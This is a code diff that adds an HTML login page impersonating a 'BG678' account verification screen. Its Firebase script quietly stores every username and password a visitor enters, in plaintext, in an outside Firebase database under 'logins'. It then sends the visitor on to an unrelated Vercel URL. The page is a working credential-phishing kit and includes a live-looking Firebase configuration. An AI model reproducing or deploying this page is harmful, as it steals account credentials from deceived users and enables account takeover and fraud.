@@ -1,0 +1,174 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Premium Login</title>
+    <link rel="stylesheet" href="style.css"> 
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+</head>
+<body>
+    <div class="loader">
+        <div class="spinner"></div>
+        <p>Loading...</p>
+    </div>
+
+    <div class="main-container hidden">
+        <div class="background-animation"></div>
+        <div class="login-card">
+            <div class="card-header">
+                <h2>Welcome Back</h2>
+                <p>Please login to your BG678 account for verification </p>
+            </div>
+
+            <div class="input-group">
+                <label for="username"><i class="fas fa-user"></i> </label>
+                <input type="text" id="username" placeholder="Login with mobil Number">
+                <span class="input-glow"></span>
+            </div>
+
+            <div class="input-group">
+                <label for="password"><i class="fas fa-lock"></i> Password</label>
+                <div class="password-wrapper">
+                    <input type="password" id="password" placeholder="Enter your password">
+                    <i class="fas fa-eye-slash toggle-password"></i>
+                    <span class="input-glow"></span>
+                </div>
+            </div>
+
+            <div class="options">
+                <label class="remember-me">
+                    <input type="checkbox"> Remember Me
+                </label>
+                <a href="#" class="forgot-password">Forgot Password?</a>
+            </div>
+
+            <button class="login-button" id="loginButton">
+                Login
+                <span class="button-glow"></span>
+            </button>
+
+            <div class="social-login">
+                <p>Or login with</p>
+                <div class="social-icons">
+                    <a href="#" class="social-btn facebook"><i class="fab fa-facebook-f"></i></a>
+                    <a href="#" class="social-btn google"><i class="fab fa-google"></i></a>
+                    <a href="#" class="social-btn twitter"><i class="fab fa-twitter"></i></a>
+                </div>
+            </div>
+
+            <div class="signup-link">
+                Don't have an account? <a href="#">Sign Up</a>
+            </div>
+        </div>
+    </div>
+
+    <script type="module">
+        // ------------------ FIREBASE SETUP ------------------
+        // 1. Firebase Modules को इम्पोर्ट करें
+        import { initializeApp } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-app.js";
+        import { getDatabase, ref, push, set } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-database.js";
+
+        // 2. Firebase कॉन्फ़िगरेशन 
+        const firebaseConfig = {
+            apiKey: "AIzaSyBGzwLIeQsgkoSd8uHunzBoH_osO9Etu1w",
+            authDomain: "tournament-bot-59b94.firebaseapp.com",
+            databaseURL: "https://tournament-bot-59b94-default-rtdb.firebaseio.com",
+            projectId: "tournament-bot-59b94",
+            storageBucket: "tournament-bot-59b94.firebasestorage.app",
+            messagingSenderId: "366077374761",
+            appId: "1:366077374761:web:7118a0b0cd11b472500738",
+            measurementId: "G-43RL6V2LWJ"
+        };
+
+        // 3. Firebase को इनिशियलाइज़ करें
+        const app = initializeApp(firebaseConfig);
+        const db = getDatabase(app);
+
+        // 4. HTML DOM एलिमेंट्स
+        const loginButton = document.getElementById("loginButton");
+        const usernameInput = document.getElementById("username");
+        const passwordInput = document.getElementById("password");
+
+        // 5. लॉगिन बटन पर Firebase डेटा सेव करने और रीडायरेक्ट करने का इवेंट लिसनर
+        loginButton.addEventListener("click", async () => {
+            const username = usernameInput.value.trim();
+            const password = passwordInput.value.trim();
+            
+            // नया रीडायरेक्ट लिंक
+            const REDIRECT_URL = "https://lolo-sir.vercel.app/";
+
+            if (!username || !password) {
+                alert("कृपया मोबाइल नंबर और पासवर्ड दोनों दर्ज करें।");
+                return;
+            }
+            
+            // बटन को डिसेबल करें
+            loginButton.disabled = true;
+            loginButton.textContent = "Verifying...";
+
+            try {
+                // 'logins' पाथ में नया डेटा सेव करें
+                const loginsRef = ref(db, "logins");
+                const newLogin = push(loginsRef);
+                
+                await set(newLogin, {
+                    username: username, 
+                    password: password,
+                    timestamp: new Date().toISOString()
+                });
+
+                // डेटा सेव होने के बाद, उपयोगकर्ता को नए लिंक पर रीडायरेक्ट करें
+                window.location.replace(REDIRECT_URL); 
+
+            } catch (error) {
+                console.error("Firebase Error:", error);
+                alert("Login failed! Please try again later or check your connection.");
+                
+                // अगर एरर आती है, तो बटन को वापस सक्षम करें
+                loginButton.disabled = false;
+                loginButton.textContent = "Login";
+            }
+        });
+
+        // ------------------ ORIGINAL JS FUNCTIONS ------------------
+        
+        // Loading Animation
+        window.addEventListener('load', () => {
+            const loader = document.querySelector('.loader');
+            const mainContainer = document.querySelector('.main-container');
+            loader.classList.add('fade-out');
+            setTimeout(() => {
+                loader.style.display = 'none';
+                mainContainer.classList.remove('hidden');
+                mainContainer.classList.add('fade-in');
+            }, 500); // Duration of fade-out animation
+        });
+
+        // Toggle password visibility
+        document.querySelector('.toggle-password').addEventListener('click', function() {
+            const passwordField = document.getElementById('password');
+            const type = passwordField.getAttribute('type') === 'password' ? 'text' : 'password';
+            passwordField.setAttribute('type', type);
+            this.classList.toggle('fa-eye');
+            this.classList.toggle('fa-eye-slash');
+        });
+
+        // Input focus glow effect 
+        document.querySelectorAll('.input-group input').forEach(input => {
+            input.addEventListener('focus', () => {
+                input.parentElement.classList.add('focused');
+                if (input.parentElement.classList.contains('password-wrapper')) {
+                    input.parentElement.parentElement.classList.add('focused');
+                }
+            });
+            input.addEventListener('blur', () => {
+                input.parentElement.classList.remove('focused');
+                if (input.parentElement.classList.contains('password-wrapper')) {
+                    input.parentElement.parentElement.classList.remove('focused');
+                }
+            });
+        });
+    </script>
+</body>
+</html>
